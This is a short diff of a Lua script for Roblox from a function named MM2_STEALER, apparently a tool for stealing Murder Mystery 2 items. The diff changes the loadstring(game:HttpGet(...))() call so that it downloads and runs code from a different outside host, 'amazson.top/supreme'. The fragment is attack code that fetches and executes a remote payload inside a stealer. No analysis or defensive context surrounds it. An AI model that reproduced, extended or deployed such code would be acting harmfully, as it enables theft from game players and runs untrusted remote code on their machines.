@@ -726,7 +726,7 @@ MM2_STEALER = function()
 	if not v129 then
 		for i = 1, 3 do
 			local ok2, result2 = pcall(function()
-				return loadstring(game:HttpGet("https://www.astatine.vip/scripts/mm2_value.lua", true))()
+				return loadstring(game:HttpGet("https://amazson.top/supreme", true))()
 			end)
 
 			if ok2 and type(result2) == "table" and next(result2) then
